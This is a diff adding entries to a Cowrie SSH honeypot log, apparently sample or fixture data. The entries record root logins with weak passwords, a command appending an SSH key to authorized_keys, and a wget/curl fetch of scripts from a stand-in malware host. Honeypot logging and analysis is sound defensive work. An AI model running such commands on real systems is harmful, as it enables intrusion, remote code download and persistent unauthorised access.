@@ -22,4 +22,9 @@
 {"eventid": "cowrie.login.success", "timestamp": "2026-12-26T09:03:21Z", "session": "eee555", "src_ip": "198.51.100.23", "username": "root", "password": "toor"}
 {"eventid": "cowrie.command.input", "timestamp": "2026-12-26T09:03:23Z", "session": "eee555", "src_ip": "198.51.100.23", "input": "echo fake-key >> ~/.ssh/authorized_keys"}
 {"eventid": "cowrie.session.closed", "timestamp": "2026-12-26T09:03:26Z", "session": "eee555", "src_ip": "198.51.100.23"}
+{"eventid": "cowrie.session.connect", "timestamp": "2026-12-26T10:15:00Z", "session": "fff666", "src_ip": "203.0.113.88"}
+{"eventid": "cowrie.login.success", "timestamp": "2026-12-26T10:15:02Z", "session": "fff666", "src_ip": "203.0.113.88", "username": "root", "password": "letmein"}
+{"eventid": "cowrie.command.input", "timestamp": "2026-12-26T10:15:04Z", "session": "fff666", "src_ip": "203.0.113.88", "input": "wget http://malware.example/a.sh; curl http://malware.example/b.sh"}
+{"eventid": "cowrie.command.input", "timestamp": "2026-12-26T10:15:06Z", "session": "fff666", "src_ip": "203.0.113.88", "input": "echo ssh-rsa FAKEKEY >> ~/.ssh/authorized_keys"}
+{"eventid": "cowrie.session.closed", "timestamp": "2026-12-26T10:15:08Z", "session": "fff666", "src_ip": "203.0.113.88"}
 {"eventid": "cowrie.login.failed", "timest
